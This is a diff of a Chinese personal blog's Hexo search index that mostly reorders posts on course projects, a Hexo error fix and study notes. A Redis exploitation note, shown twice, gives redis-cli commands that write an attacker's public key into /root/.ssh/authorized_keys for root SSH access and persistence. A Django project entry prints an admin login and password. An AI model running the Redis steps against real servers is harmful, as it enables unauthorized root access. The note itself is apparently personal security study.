-<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">redis-cli -h 192.168.33.134        #连接目标主机redis</span><br><span class="line">config get dir                  #检查当前保存路径</span><br><span class="line">config get dbfilename              #检查保存文件名</span><br><span class="line">config set dir /root/.ssh/         #设置保存路径</span><br><span class="line">config set dbfilename authorized_keys #设置保存文件名</span><br><span class="line">set xz &quot;\n\n\n 公钥 \n\n\n&quot;         #将公钥写入xz健</span><br><span class="line">save                         #进行保存    </span><br></pre></td></tr></table></figure>
-
-<p>可以用于维持权限</p>
-<p><a href="https://www.freebuf.com/articles/web/249238.html">参考链接</a></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>Redis漏洞利用</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>RMI</title>
     <url>/2024/04/22/RMI/</url>
     <content><![CDATA[<h1 id="RMI原文"><a href="#RMI原文" class="headerlink" title="RMI原文"></a>RMI<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/java%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/RMI%E7%AF%871/">原文</a></h1><h2 id="简介"><a href="#简介" class="headerlink" title="简介"></a>简介</h2><p>Java的RMI远程调用是指，一个JVM中的代码可以通过网络实现远程调用另一个JVM的某个方法。RMI是Remote Method Invocation的缩写。提供服务的一方我们称之为服务器，而实现远程调用的一方我们称之为客户端。</p>
@@ -484,73 +455,32 @@
       </tags>
   </entry>
   <entry>
-    <title>stm32_88点阵式_俄罗斯方块</title>
-    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
-    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
-<p>这个点阵式焊反了，需要自己改</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
-<p>整体</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
-<p>游戏时：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
-<p>游戏结束会滚动显示end 和游戏分数</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
-<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>stm32_88点阵式_俄罗斯方块</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>django·blog</title>
-    <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
-    <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857894.png"></p>
-<p>注册</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857016.png"></p>
-<p>未登录时主页：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857626.png"></p>
-<p>登陆之后</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857713.png"></p>
-<p>归档页面，可以根据标签筛选和排序</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858608.png"></p>
-<p>详情页</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858348.png"></p>
-<p>账号&#x2F;密码：admin&#x2F;Zxd040404</p>
-<p>在这里改数据库配置：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111902242.png"></p>
-<p>项目地址：</p>
-<p><a href="https://github.com/hanggerui88/myblog/tree/master">https://github.com/hanggerui88/myblog/tree/master</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>django·blog</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>hexo报错</title>
-    <url>/2025/07/11/hexo%E6%8A%A5%E9%94%99/</url>
-    <content><![CDATA[<h1 id="hexo报错"><a href="#hexo报错" class="headerlink" title="hexo报错"></a>hexo报错</h1><p>报错信息：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111823344.png"></p>
-<p>提示是push有问题，找到git的目录，git bash here</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111825569.png"></p>
-<p>再pull,push就没问题了</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111828227.png"></p>
-<p>接下来就</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">hexo clean</span><br><span class="line">hexo g</span><br><span class="line">hexo d</span><br></pre></td></tr></table></figure>
+    <title>ssh-keygen 公钥登录服务器</title>
+    <url>/2024/04/25/Redis%E7%B3%BB%E5%88%97%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</url>
+    <content><![CDATA[<h1 id="Redis漏洞利用"><a href="#Redis漏洞利用" class="headerlink" title="Redis漏洞利用"></a>Redis漏洞利用</h1><h2 id="写-ssh-keygen-公钥登录服务器"><a href="#写-ssh-keygen-公钥登录服务器" class="headerlink" title="写 ssh-keygen 公钥登录服务器"></a>写 ssh-keygen 公钥登录服务器</h2><ul>
+<li>原理：</li>
+</ul>
+<p> SSH提供两种登录验证方式，一种是口令验证也就是账号密码登录，另一种是密钥验证。 </p>
+<p> 客户端生成私钥和公钥，并把公钥拷贝给服务器端 ， 客户端收到服务器发来的加密后的消息后使用私钥解密，并把解密后的结果发给服务器用于验证 </p>
+<ul>
+<li><strong>利用条件：</strong></li>
+</ul>
+<p>1、Redis服务使用ROOT账号启动</p>
+<p>2、服务器开放了SSH服务，而且允许使用密钥登录 - </p>
+<ul>
+<li>漏洞利用</li>
+</ul>
+<p>根据原理，只要只要把自己公钥上传到服务端就可以</p>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">redis-cli -h 192.168.33.134        #连接目标主机redis</span><br><span class="line">config get dir                  #检查当前保存路径</span><br><span class="line">config get dbfilename              #检查保存文件名</span><br><span class="line">config set dir /root/.ssh/         #设置保存路径</span><br><span class="line">config set dbfilename authorized_keys #设置保存文件名</span><br><span class="line">set xz &quot;\n\n\n 公钥 \n\n\n&quot;         #将公钥写入xz健</span><br><span class="line">save                         #进行保存    </span><br></pre></td></tr></table></figure>
 
+<p>可以用于维持权限</p>
+<p><a href="https://www.freebuf.com/articles/web/249238.html">参考链接</a></p>
 ]]></content>
       <categories>
-        <category>其他</category>
+        <category>网络安全</category>
       </categories>
       <tags>
-        <tag>hexo报错</tag>
+        <tag>Redis漏洞利用</tag>
       </tags>
   </entry>
   <entry>
@@ -763,6 +693,91 @@
       </tags>
   </entry>
   <entry>
+    <title>hexo报错</title>
+    <url>/2025/07/11/hexo%E6%8A%A5%E9%94%99/</url>
+    <content><![CDATA[<h1 id="hexo报错"><a href="#hexo报错" class="headerlink" title="hexo报错"></a>hexo报错</h1><p>报错信息：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111823344.png"></p>
+<p>提示是push有问题，找到git的目录，git bash here</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111825569.png"></p>
+<p>再pull,push就没问题了</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111828227.png"></p>
+<p>接下来就</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">hexo clean</span><br><span class="line">hexo g</span><br><span class="line">hexo d</span><br></pre></td></tr></table></figure>
+
+]]></content>
+      <categories>
+        <category>其他</category>
+      </categories>
+      <tags>
+        <tag>hexo报错</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>django·blog</title>
+    <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
+    <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857894.png"></p>
+<p>注册</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857016.png"></p>
+<p>未登录时主页：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857626.png"></p>
+<p>登陆之后</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857713.png"></p>
+<p>归档页面，可以根据标签筛选和排序</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858608.png"></p>
+<p>详情页</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858348.png"></p>
+<p>账号&#x2F;密码：admin&#x2F;Zxd040404</p>
+<p>在这里改数据库配置：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111902242.png"></p>
+<p>项目地址：</p>
+<p><a href="https://github.com/hanggerui88/myblog/tree/master">https://github.com/hanggerui88/myblog/tree/master</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>django·blog</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>stm32_88点阵式_俄罗斯方块</title>
+    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
+    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
+<p>这个点阵式焊反了，需要自己改</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
+<p>整体</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
+<p>游戏时：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
+<p>游戏结束会滚动显示end 和游戏分数</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
+<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>stm32_88点阵式_俄罗斯方块</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>习思想</title>
+    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
+    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
+<blockquote>
+<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
+</blockquote>
+]]></content>
+      <categories>
+        <category>考公</category>
+      </categories>
+      <tags>
+        <tag>习思想</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>ssrf-ctfhub</title>
     <url>/2024/04/25/ssrf-ctfhub/</url>
     <content><![CDATA[<h1 id="ssrf-ctfhub"><a href="#ssrf-ctfhub" class="headerlink" title="ssrf-ctfhub"></a>ssrf-ctfhub</h1><h2 id="什么是-SSRF"><a href="#什么是-SSRF" class="headerlink" title="什么是 SSRF?"></a>什么是 SSRF?</h2><p>攻击者从外网通过 SSRF 攻击访问到内网，接着对内网的应用展开攻击，这些应用包括但不限于 MySQL，redis，SMTP 等等 ……</p>
@@ -921,33 +936,6 @@
       </tags>
   </entry>
   <entry>
-    <title>人生目标1.0</title>
-    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
-    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>人生目标</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>习思想</title>
-    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
-    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
-<blockquote>
-<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
-</blockquote>
-]]></content>
-      <categories>
-        <category>考公</category>
-      </categories>
-      <tags>
-        <tag>习思想</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>住宿登记辅助系统</title>
     <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
@@ -963,6 +951,18 @@
       </categories>
       <tags>
         <tag>java</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>人生目标1.0</title>
+    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
+    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>人生目标</tag>
       </tags>
   </entry>
   <entry>
@@ -1250,6 +1250,35 @@
       </tags>
   </entry>
   <entry>
+    <title>强化大脑</title>
+    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
+    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
+<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
+</ul>
+<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
+<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
+<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
+</ul>
+<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
+<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
+<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
+<li><strong>决策</strong>：长远的目光</li>
+</ol>
+<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
+<li>每日复盘—— 书面笔记</li>
+<li>每日数字记录 —— 书面笔记</li>
+<li>书面思考 —— 「内存配合读写磁盘」</li>
+<li>定期总结归纳 —— 电子笔记</li>
+</ul>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>认知训练</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>携程酒店数据爬虫笔记</title>
     <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
     <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
@@ -1270,6 +1299,18 @@
       <tags>
         <tag>爬虫</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>考研</title>
+    <url>/2026/12/10/%E8%80%83%E7%A0%94/</url>
+    <content><![CDATA[<blockquote>
+<p>本页为「考研」分类的占位说明页。</p>
+</blockquote>
+<p>目前该分类暂无文章。后续如有考研相关的学习笔记与记录，将统一归入 <strong>考研</strong> 分类，届时可直接替换或删除本页。</p>
+]]></content>
+      <categories>
+        <category>考研</category>
+      </categories>
   </entry>
   <entry>
     <title>简单逻辑学</title>
@@ -1341,18 +1382,6 @@
       <tags>
         <tag>简单逻辑学</tag>
       </tags>
-  </entry>
-  <entry>
-    <title>考研</title>
-    <url>/2026/12/10/%E8%80%83%E7%A0%94/</url>
-    <content><![CDATA[<blockquote>
-<p>本页为「考研」分类的占位说明页。</p>
-</blockquote>
-<p>目前该分类暂无文章。后续如有考研相关的学习笔记与记录，将统一归入 <strong>考研</strong> 分类，届时可直接替换或删除本页。</p>
-]]></content>
-      <categories>
-        <category>考研</category>
-      </categories>
   </entry>
   <entry>
     <title>豆瓣图书爬虫学习笔记</title>
